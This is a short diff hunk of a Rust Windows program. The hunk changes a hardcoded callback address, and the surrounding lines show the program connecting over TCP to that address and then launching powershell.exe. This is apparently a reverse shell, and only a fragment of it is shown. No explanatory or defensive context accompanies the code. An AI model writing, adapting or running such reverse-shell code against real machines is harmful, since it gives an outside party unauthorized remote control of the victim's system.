@@ -7,7 +7,7 @@ use std::thread;
 use std::os::windows::process::CommandExt;
 
 fn main() {
-    let addr = "192.168.137.145:3991";
+    let addr = "192.168.137.220:3991";
     
     if let Ok(mut stream) = TcpStream::connect(addr) {
         let mut child = Command::new("powershell.exe")
